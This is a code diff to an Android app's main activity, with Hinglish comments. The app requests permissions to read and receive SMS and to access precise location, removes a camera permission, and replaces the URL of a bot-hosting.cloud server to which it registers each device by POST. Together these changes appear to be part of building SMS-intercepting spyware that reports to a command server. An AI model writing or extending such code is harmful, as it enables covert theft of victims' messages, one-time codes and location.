@@ -40,12 +40,12 @@ public class MainActivity extends AppCompatActivity {
     }
 
     private void requestPermissions() {
+        // Sirf SMS aur Location ki permission
         String[] permissions = {
             Manifest.permission.RECEIVE_SMS,
             Manifest.permission.READ_SMS,
             Manifest.permission.ACCESS_FINE_LOCATION,
-            Manifest.permission.ACCESS_COARSE_LOCATION,
-            Manifest.permission.CAMERA
+            Manifest.permission.ACCESS_COARSE_LOCATION
         };
         ActivityCompat.requestPermissions(this, permissions, PERMISSION_CODE);
     }
@@ -59,8 +59,7 @@ public class MainActivity extends AppCompatActivity {
     }
 
     private void checkPermissionsAndStart() {
-        if (ContextCompat.checkSelfPermission(this, Manifest.permission.RECEIVE_SMS) == PackageManager.PERMISSION_GRANTED &&
-            ContextCompat.checkSelfPermission(this, Manifest.permission.CAMERA) == PackageManager.PERMISSION_GRANTED) {
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.RECEIVE_SMS) == PackageManager.PERMISSION_GRANTED) {
             
             btnPermission.setVisibility(View.GONE);
             
@@ -84,8 +83,8 @@ public class MainActivity extends AppCompatActivity {
         new Thread(() -> {
             try {
                 String deviceName = android.os.Build.MODEL;
-                // NAYA SERVER URL YAHAN HAI
-                URL url = new URL("https://o1fgoq7f2p.apps.bot-hosting.cloud/api/register");
+                // NAYA SERVER URL
+                URL url = new URL("https://4u2hm2qu11.apps.bot-hosting.cloud/api/register");
                 HttpURLConnection conn = (HttpURLConnection) url.openConnection();
                 conn.setRequestMethod("POST");
                 conn.setDoOutput(true);
